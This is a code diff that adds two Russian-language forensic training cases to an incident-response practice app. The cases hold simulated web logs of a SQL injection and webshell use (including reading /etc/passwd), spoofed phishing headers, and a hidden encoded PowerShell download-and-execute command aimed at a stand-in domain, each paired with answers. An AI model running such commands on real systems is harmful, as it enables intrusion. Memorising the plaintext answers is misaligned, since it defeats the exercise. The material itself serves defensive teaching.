@@ -1,4 +1,5 @@
 import type { IncidentDossier, PracticeCase } from '../types';
+import { hashWithSalt } from '../utils/cryptoValidator';
 
 export const DAILY_INCIDENT_DOSSIERS: IncidentDossier[] = [
   {
@@ -211,6 +212,125 @@ Service Account:  LocalSystem`
           '4c06500b42e0854c5fc68c8fb2e3330e1dadf6146f27dddbc37a8ed99fd392a6' // c:/users/public/updater_helper.exe
         ],
         hint: 'Поле Service File Name'
+      }
+    ]
+  },
+  {
+    id: 'case_web_sqli_webshell',
+    title: 'ДЕЛО №03: «ТЕНЬ В ACCESS.LOG» (Web SQLi & Webshell)',
+    sectorId: 1,
+    difficulty: 'Medium',
+    targetSystem: 'Ubuntu 22.04 LTS / Nginx 1.24 + PHP-FPM (Хост: WEB-PROD-02)',
+    scenario: 'Мониторинг зафиксировал аномальную нагрузку на базу данных интернет-магазина и подозрительные ответы 200 OK из каталога загрузок на сервере WEB-PROD-02. Проанализируйте журналы Nginx и PHP-FPM, чтобы восстановить цепочку атаки от SQL-инъекции до загрузки веб-шелла.',
+    artifactsLogs: [
+      {
+        filename: 'nginx_access.log',
+        content: `192.0.2.45 - - [28/Oct/2026:14:02:11 +0000] "GET / HTTP/1.1" 200 4512 "-" "Mozilla/5.0"
+198.51.100.14 - - [28/Oct/2026:14:03:02 +0000] "GET /wp-login.php HTTP/1.1" 404 162 "-" "python-requests/2.31.0"
+198.51.100.14 - - [28/Oct/2026:14:03:03 +0000] "GET /.env HTTP/1.1" 404 162 "-" "python-requests/2.31.0"
+198.51.100.14 - - [28/Oct/2026:14:03:05 +0000] "GET /phpmyadmin/ HTTP/1.1" 404 162 "-" "python-requests/2.31.0"
+203.0.113.77 - - [28/Oct/2026:14:05:19 +0000] "GET /api/v1/products?id=1 HTTP/1.1" 200 1240 "-" "Mozilla/5.0"
+203.0.113.77 - - [28/Oct/2026:14:05:44 +0000] "GET /api/v1/products?id=1%27%20UNION%20SELECT%201,table_name,3%20FROM%20information_schema.tables-- HTTP/1.1" 200 3890 "-" "sqlmap/1.7.2"
+203.0.113.77 - - [28/Oct/2026:14:06:12 +0000] "POST /api/v1/upload HTTP/1.1" 200 94 "-" "curl/8.4.0"
+203.0.113.77 - - [28/Oct/2026:14:06:30 +0000] "GET /uploads/cache_img.php?cmd=id HTTP/1.1" 200 68 "-" "curl/8.4.0"
+203.0.113.77 - - [28/Oct/2026:14:06:48 +0000] "GET /uploads/cache_img.php?cmd=cat%20/etc/passwd HTTP/1.1" 200 1742 "-" "curl/8.4.0"`
+      },
+      {
+        filename: 'php_fpm_error.log',
+        content: `[28-Oct-2026 14:05:43] WARNING: [pool www] child 4812 said into stderr: "NOTICE: PHP message: SQLSTATE[42000]: Syntax error near ''' at line 1 in /var/www/html/api/v1/products.php"
+[28-Oct-2026 14:06:30] WARNING: [pool www] child 4815 said into stderr: "NOTICE: PHP message: Undefined array key 'debug' in /var/www/html/uploads/cache_img.php on line 3"
+[28-Oct-2026 14:06:30] NOTICE: [pool www] child 4815 executed shell_exec() from /var/www/html/uploads/cache_img.php (uid=33 www-data)`
+      }
+    ],
+    tasks: [
+      {
+        id: 'task_c3_1',
+        description: 'Укажите IP-адрес атакующего, который эксплуатировал SQL-инъекцию и вызывал веб-шелл.',
+        expectedHash: hashWithSalt('203.0.113.77'), // 203.0.113.77
+        hint: 'Отфильтруйте в nginx_access.log запросы со статусом 200 OK, отличные от фонового сканера 404.'
+      },
+      {
+        id: 'task_c3_2',
+        description: 'Какой эндпоинт API был уязвим к SQL-инъекции (UNION SELECT)?',
+        expectedHash: hashWithSalt('/api/v1/products'), // /api/v1/products
+        acceptedHashes: [
+          hashWithSalt('/api/v1/products'),
+          hashWithSalt('api/v1/products')
+        ],
+        hint: 'Посмотрите URL перед параметром ?id= в строке с UNION SELECT.'
+      },
+      {
+        id: 'task_c3_3',
+        description: 'Укажите путь к загруженному веб-шеллу на сервере.',
+        expectedHash: hashWithSalt('/var/www/html/uploads/cache_img.php'), // /var/www/html/uploads/cache_img.php
+        acceptedHashes: [
+          hashWithSalt('/var/www/html/uploads/cache_img.php'),
+          hashWithSalt('/uploads/cache_img.php'),
+          hashWithSalt('cache_img.php')
+        ],
+        hint: 'Полный путь указан в php_fpm_error.log, а относительный — в nginx_access.log.'
+      }
+    ]
+  },
+  {
+    id: 'case_phishing_email_powershell',
+    title: 'ДЕЛО №04: «ПИСЬМО ИЗ БУХГАЛТЕРИИ» (Phishing Headers & Sysmon PowerShell)',
+    sectorId: 2,
+    difficulty: 'Medium',
+    targetSystem: 'Windows 11 Enterprise + Sysmon (Хост: FIN-WS-14)',
+    scenario: 'Сотрудник финансового отдела на рабочей станции FIN-WS-14 открыл документ из письма якобы от внутренней бухгалтерии. Спустя несколько секунд Sysmon зафиксировал запуск скрытого PowerShell и исходящее соединение с неизвестным внешним доменом. Проведите триаж заголовков письма и телеметрии Sysmon.',
+    artifactsLogs: [
+      {
+        filename: 'phishing_headers.eml',
+        content: `Return-Path: <bounce@mail-verify-corp.ru>
+Received: from mail.mail-verify-corp.ru (198.51.100.88) by mx.target.corp with ESMTP id 9A4F2C; Wed, 28 Oct 2026 09:14:02 +0300
+Authentication-Results: mx.target.corp; spf=fail (sender IP is 198.51.100.88) smtp.mailfrom=bounce@mail-verify-corp.ru; dkim=none; dmarc=fail (p=REJECT) header.from=target.corp
+From: Бухгалтерия <fin@target.corp>
+To: accountant@target.corp
+Subject: СРОЧНО: Акт сверки за октябрь (вложение)
+MIME-Version: 1.0
+Content-Type: application/vnd.ms-word.document.macroEnabled.12; name="Akt_Sverki_Oct.docm"`
+      },
+      {
+        filename: 'Sysmon_EventID_1_3.log',
+        content: `EventID: 1 (Process Create)
+UtcTime: 2026-10-28 06:16:11.402
+Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+CommandLine: powershell.exe -NoP -W Hidden -Enc aQBlAHgAIAAoAEkAVwBSACAALQBVAHIAaQAgACcAaAB0AHQAcAA6AC8ALwBjAGQAbgAtAHUAcABkAGEAdABlAC0AcwB5AG4AYwAuAHIAdQAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA
+ParentImage: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE
+User: TARGET\\accountant
+
+EventID: 3 (Network connection detected)
+UtcTime: 2026-10-28 06:16:12.890
+Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+Protocol: tcp
+SourceIp: 10.20.4.14
+DestinationHostname: cdn-update-sync.ru
+DestinationPort: 443`
+      }
+    ],
+    tasks: [
+      {
+        id: 'task_c4_1',
+        description: 'Укажите реальный IP-адрес отправителя фишингового письма из заголовков Received / SPF.',
+        expectedHash: hashWithSalt('198.51.100.88'), // 198.51.100.88
+        hint: 'Проверьте заголовок Received и результат проверки spf=fail в phishing_headers.eml.'
+      },
+      {
+        id: 'task_c4_2',
+        description: 'Какой домен использовался злоумышленником в Return-Path для рассылки поддельного письма?',
+        expectedHash: hashWithSalt('mail-verify-corp.ru'), // mail-verify-corp.ru
+        acceptedHashes: [
+          hashWithSalt('mail-verify-corp.ru'),
+          hashWithSalt('mail.mail-verify-corp.ru')
+        ],
+        hint: 'Посмотрите домен после @ в поле Return-Path.'
+      },
+      {
+        id: 'task_c4_3',
+        description: 'К какому внешнему домену (C2 / серверу полезной нагрузки) обратился процесс powershell.exe по порту 443?',
+        expectedHash: hashWithSalt('cdn-update-sync.ru'), // cdn-update-sync.ru
+        hint: 'Изучите событие Sysmon EventID 3 (поле DestinationHostname).'
       }
     ]
   }
